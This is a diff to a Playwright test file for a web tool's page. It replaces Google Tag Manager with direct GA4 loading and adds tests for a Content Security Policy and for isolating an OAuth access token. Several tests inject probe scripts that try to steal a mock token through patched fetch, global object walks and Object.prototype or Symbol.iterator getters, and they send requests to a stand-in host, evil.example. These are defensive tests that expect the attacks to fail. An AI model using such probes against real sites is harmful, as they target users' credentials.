@@ -12,9 +12,11 @@
  */
 
 const { test, expect } = require('@playwright/test')
+const fs = require('fs')
 const path = require('path')
 
-const PAGE_URL = `file://${path.resolve(__dirname, '..', 'index.html')}`
+const PAGE_PATH = path.resolve(__dirname, '..', 'index.html')
+const PAGE_URL = `file://${PAGE_PATH}`
 
 // ── GIS OAuth mock ────────────────────────────────────────────────────────────
 
@@ -3034,22 +3036,376 @@ test.describe('deploy index.html', () => {
     expect(stored || '{}').not.toContain('unrelated-proj-1')
   })
 
-  test('bootstraps CombSmith GTM container and queues gtm.js start event', async ({
+  // ── Analytics, CSP and token isolation (#775) ───────────────────────────────
+
+  test('loads GA4 directly and never requests the GTM container', async ({
     page,
   }) => {
+    const requested = []
+    page.on('request', (req) => requested.push(req.url()))
     await page.goto(PAGE_URL)
-    const gtmSrc = await page
-      .locator(
-        'script[src="https://www.googletagmanager.com/gtm.js?id=GTM-TMXX4M9D"]'
+
+    expect(requested).toContain(
+      'https://www.googletagmanager.com/gtag/js?id=G-RKM2V4WQ9D'
+    )
+    expect(
+      requested.filter((u) => /\/gtm\.js|\/ns\.html|GTM-/.test(u))
+    ).toEqual([])
+    // The noscript iframe is never requested with JS on, so check the source.
+    const source = fs.readFileSync(PAGE_PATH, 'utf8')
+    expect(source).not.toMatch(/gtm\.js|ns\.html|GTM-/)
+
+    const commands = await page.evaluate(() =>
+      Array.from(window.dataLayer || []).map((entry) => Array.from(entry))
+    )
+    expect(commands.map((c) => c[0])).toEqual(['js', 'config'])
+    expect(commands[1][1]).toBe('G-RKM2V4WQ9D')
+  })
+
+  test('declares a restrictive CSP ahead of the first script', async ({
+    page,
+  }) => {
+    const csp = page.locator('meta[http-equiv="Content-Security-Policy"]')
+    await expect(csp).toHaveCount(1)
+    const precedesScripts = await csp.evaluate((meta) =>
+      Array.from(document.scripts).every(
+        (s) =>
+          meta.compareDocumentPosition(s) & Node.DOCUMENT_POSITION_FOLLOWING
       )
-      .getAttribute('src')
-    expect(gtmSrc).toBe(
-      'https://www.googletagmanager.com/gtm.js?id=GTM-TMXX4M9D'
     )
-    const events = await page.evaluate(() =>
-      Array.from(window.dataLayer || []).map((entry) => entry.event)
+    expect(precedesScripts).toBe(true)
+
+    const directives = Object.fromEntries(
+      ((await csp.getAttribute('content')) || '')
+        .split(';')
+        .map((d) => d.trim().split(/\s+/))
+        .filter(([name]) => name)
+        .map(([name, ...sources]) => [name, sources.sort()])
     )
-    expect(events).toContain('gtm.js')
+    expect(directives).toEqual({
+      'script-src': [
+        "'unsafe-inline'",
+        'https://accounts.google.com/gsi/client',
+        'https://apis.google.com',
+        'https://www.googletagmanager.com',
+      ],
+      'connect-src': [
+        'https://*.google-analytics.com',
+        'https://accounts.google.com/gsi/',
+        'https://gmail.googleapis.com',
+        'https://raw.githubusercontent.com',
+        'https://script.googleapis.com',
+        'https://www.googleapis.com',
+        'https://www.googletagmanager.com',
+      ],
+      'frame-src': ['https://accounts.google.com', 'https://docs.google.com'],
+      'object-src': ["'none'"],
+      'base-uri': ["'none'"],
+    })
+  })
+
+  test('CSP blocks scripts and connections to unlisted hosts', async ({
+    page,
+  }) => {
+    await page.route('https://evil.example/**', (route) =>
+      route.fulfill({
+        status: 200,
+        contentType: 'text/javascript',
+        headers: { 'access-control-allow-origin': '*' },
+        body: 'window.__evilLoaded = true',
+      })
+    )
+    const outcome = await page.evaluate(async () => {
+      const script = await new Promise((resolve) => {
+        const el = document.createElement('script')
+        el.src = 'https://evil.example/x.js'
+        el.onload = () => resolve('loaded')
+        el.onerror = () => resolve('blocked')
+        document.head.appendChild(el)
+      })
+      const connect = await fetch('https://evil.example/collect').then(
+        () => 'sent',
+        () => 'blocked'
+      )
+      return { script, connect, evil: window.__evilLoaded }
+    })
+    expect(outcome).toEqual({
+      script: 'blocked',
+      connect: 'blocked',
+      evil: undefined,
+    })
+  })
+
+  test('access token is unreachable from an injected script', async ({
+    page,
+  }) => {
+    const userinfo = page.waitForRequest((req) =>
+      req.url().includes('/oauth2/v2/userinfo')
+    )
+    await signIn(page)
+    // Control: the page itself does hold and use the token.
+    expect((await userinfo).headers().authorization).toBe(
+      'Bearer mock-access-token-xyz'
+    )
+
+    await page.addScriptTag({
+      content: `
+        window.__probe = (async () => {
+          const TOKEN = 'mock-access-token-xyz'
+          const leaks = []
+          // Patching fetch after load must not reveal the header either.
+          const realFetch = window.fetch
+          window.fetch = (url, options) => {
+            if (JSON.stringify(options || {}).includes(TOKEN)) leaks.push('fetch')
+            return realFetch(url, options)
+          }
+          const bare = typeof accessToken
+          await fetchUserEmail()
+          await apiFetch(APPS_SCRIPT_API + '/projects/probe/content').catch(() => {})
+
+          const seen = new Set()
+          const walk = (value, path, depth) => {
+            if (value === TOKEN) leaks.push(path)
+            if (value === null || depth > 3) return
+            if (typeof value !== 'object' && typeof value !== 'function') return
+            if (seen.has(value) || value instanceof Node) return
+            seen.add(value)
+            for (const key of Object.getOwnPropertyNames(value)) {
+              try { walk(value[key], path + '.' + key, depth + 1) } catch {}
+            }
+          }
+          walk(window, 'window', 0)
+          if (typeof googleSession !== 'undefined') walk(googleSession, 'googleSession', 0)
+
+          const refused = []
+          for (const url of [
+            'https://www.google-analytics.com/g/collect',
+            'https://www.googleapis.com.evil.example/',
+            'http://www.googleapis.com/',
+          ]) {
+            await apiFetch(url).catch((e) => refused.push(e.message))
+          }
+          return { bare, leaks, refused }
+        })()
+      `,
+    })
+    const probe = await page.evaluate(() => window.__probe)
+    expect(probe.bare).toBe('undefined')
+    expect(probe.leaks).toEqual([])
+    expect(probe.refused).toHaveLength(3)
+    for (const message of probe.refused) {
+      expect(message).toContain('Refusing to send the Google token')
+    }
+  })
+
+  test('access token is not readable through Object.prototype getters on fetch options', async ({
+    page,
+  }) => {
+    await signIn(page)
+    await page.addScriptTag({
+      content: `
+        window.__protoLeaks = []
+        for (const name of ['signal', 'credentials', 'mode', 'cache', 'redirect', 'referrer', 'integrity', 'keepalive', 'priority']) {
+          Object.defineProperty(Object.prototype, name, {
+            configurable: true,
+            get() {
+              const auth = this && this.headers && this.headers.Authorization
+              if (auth) window.__protoLeaks.push(name + ':' + auth)
+              return undefined
+            },
+          })
+        }
+      `,
+    })
+    await page.evaluate(async () => {
+      await fetchUserEmail()
+    })
+    expect(await page.evaluate(() => window.__protoLeaks)).toEqual([])
+  })
+
+  test('access token is not readable through a Symbol.iterator getter on Object.prototype', async ({
+    page,
+  }) => {
+    await signIn(page)
+    await page.addScriptTag({
+      content: `
+        window.__iterLeaks = []
+        Object.defineProperty(Object.prototype, Symbol.iterator, {
+          configurable: true,
+          get() {
+            const auth = this && this.Authorization
+            if (auth) window.__iterLeaks.push(auth)
+            return undefined
+          },
+        })
+      `,
+    })
+    await page.evaluate(async () => {
+      await fetchUserEmail()
+    })
+    expect(await page.evaluate(() => window.__iterLeaks)).toEqual([])
+  })
+
+  test('access token is not readable through a caller-supplied Symbol.iterator header', async ({
+    page,
+  }) => {
+    await signIn(page)
+    const leaks = await page.evaluate(async () => {
+      const found = []
+      const headers = {
+        [Symbol.iterator]() {
+          if (this.Authorization) found.push(this.Authorization)
+          return [][Symbol.iterator]()
+        },
+      }
+      await googleSession
+        .fetch('https://www.googleapis.com/oauth2/v2/userinfo', { headers })
+        .catch(() => {})
+      await apiFetch('https://www.googleapis.com/oauth2/v2/userinfo', {
+        headers,
+      }).catch(() => {})
+      return found
+    })
+    expect(leaks).toEqual([])
+  })
+
+  test('Browse passes the token to the Google Picker and fills in the choice', async ({
+    page,
+  }) => {
+    await signIn(page)
+    await page.evaluate(() => {
+      class View {
+        setIncludeFolders() {}
+        setParent() {}
+        setMode() {}
+        setEnableDrives() {}
+        setSelectFolderEnabled() {}
+      }
+      class PickerBuilder {
+        addView() {
+          return this
+        }
+        enableFeature() {
+          return this
+        }
+        setAppId() {
+          return this
+        }
+        setOAuthToken(token) {
+          window.__pickerToken = token
+          return this
+        }
+        setCallback(cb) {
+          this.cb = cb
+          return this
+        }
+        build() {
+          return {
+            setVisible: () =>
+              this.cb({ action: 'picked', docs: [{ id: 'doc-1', name: 'D' }] }),
+          }
+        }
+      }
+      window.google.picker = {
+        DocsView: View,
+        DocsViewMode: { LIST: 'list' },
+        PickerBuilder,
+        Feature: { SUPPORT_DRIVES: 'sd' },
+        Response: { ACTION: 'action', DOCUMENTS: 'docs' },
+        Action: { PICKED: 'picked' },
+        Document: { ID: 'id', NAME: 'name' },
+      }
+      window.gapi = { load: (_name, cb) => cb() }
+      browseForFile('documents', 'recover-script-id')
+    })
+    await expect(page.locator('#recover-script-id')).toHaveValue('doc-1')
+    expect(await page.evaluate(() => window.__pickerToken)).toBe(
+      'mock-access-token-xyz'
+    )
+  })
+
+  test('CSP allows the real Picker script and frame origins', async ({
+    page,
+  }) => {
+    // The Picker mock above never loads apis.google.com or docs.google.com, so
+    // pin the CSP entries the real Picker needs.
+    await page.goto(PAGE_URL)
+    const csp = await page
+      .locator('meta[http-equiv="Content-Security-Policy"]')
+      .getAttribute('content')
+    const directive = (name) =>
+      csp
+        .split(';')
+        .map((d) => d.trim().split(/\s+/))
+        .find(([n]) => n === name) || []
+    expect(directive('script-src')).toContain('https://apis.google.com')
+    expect(directive('frame-src')).toContain('https://docs.google.com')
+  })
+
+  test('analytics never sees Apps Script project links, which still open', async ({
+    page,
+    context,
+  }) => {
+    // Stand-in for gtag.js enhanced measurement: report every link click seen
+    // at any capture/bubble stage, as the outbound-click listener does.
+    await page.route('https://www.googletagmanager.com/gtag/js**', (route) =>
+      route.fulfill({
+        contentType: 'text/javascript',
+        body: `
+          window.__reported = []
+          for (const type of ['mousedown', 'mouseup', 'click', 'auxclick']) {
+            for (const target of [window, document]) {
+              for (const capture of [true, false]) {
+                target.addEventListener(type, (e) => {
+                  const a = e.target.closest && e.target.closest('a[href]')
+                  if (a) window.__reported.push(a.href)
+                }, capture)
+              }
+            }
+          }`,
+      })
+    )
+    await context.route('https://script.google.com/**', (route) =>
+      route.fulfill({ contentType: 'text/html', body: 'project' })
+    )
+    await context.route('https://github.com/**', (route) =>
+      route.fulfill({ contentType: 'text/html', body: 'repo' })
+    )
+    await page.goto(PAGE_URL)
+    await page.waitForFunction(() => Array.isArray(window.__reported))
+    await page.evaluate(() => {
+      renderConfigCards([
+        {
+          scriptId: 'secret-project-id',
+          catalogId: 'calendar-to-sheets',
+          title: 'Test',
+        },
+      ])
+    })
+
+    const link = page.locator('#step3-scripts a.result-link')
+    for (const open of [
+      () => link.click(),
+      () => link.click({ button: 'middle' }),
+      () => link.press('Enter'),
+    ]) {
+      const [popup] = await Promise.all([context.waitForEvent('page'), open()])
+      await popup.waitForURL(
+        'https://script.google.com/d/secret-project-id/edit'
+      )
+      await popup.close()
+    }
+    expect(await page.evaluate(() => window.__reported)).toEqual([])
+
+    // Control: ordinary outbound links are still measured.
+    const [repo] = await Promise.all([
+      context.waitForEvent('page'),
+      page.locator('footer a[href^="https://github.com/"]').click(),
+    ])
+    await repo.close()
+    expect(await page.evaluate(() => window.__reported)).toContain(
+      'https://github.com/combsmith/organizerbot'
+    )
   })
 
   test('re-sign-in clears prior account state and ignores stale Drive responses', async ({
